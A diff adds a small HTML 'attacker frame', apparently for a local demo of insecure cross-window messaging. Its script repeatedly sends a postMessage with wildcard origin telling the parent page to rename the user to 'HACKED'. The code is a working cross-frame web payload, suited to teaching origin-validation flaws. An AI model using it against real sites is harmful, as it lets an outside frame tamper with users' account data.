@@ -1,0 +1,14 @@
+<!doctype html>
+<!-- 😈 The attacker's frame (loaded from 127.0.0.1). It tells its parent page to change the user's display name. -->
+<html lang="en">
+<head><meta charset="utf-8" /><title>attacker frame</title>
+<style>body{margin:0;background:#2a1216;color:#ff5d6c;font:14px system-ui;padding:12px}</style></head>
+<body>
+  <b>😈 Attacker frame</b><br />Every 3s: postMessage(&quot;set-display-name&quot;, &quot;HACKED…&quot;) to my parent.
+  <script>
+    const send = () => window.parent.postMessage({ type: "set-display-name", name: "HACKED by 127.0.0.1 😈" }, "*");
+    setTimeout(send, 1500);
+    setInterval(send, 3000);
+  </script>
+</body>
+</html>
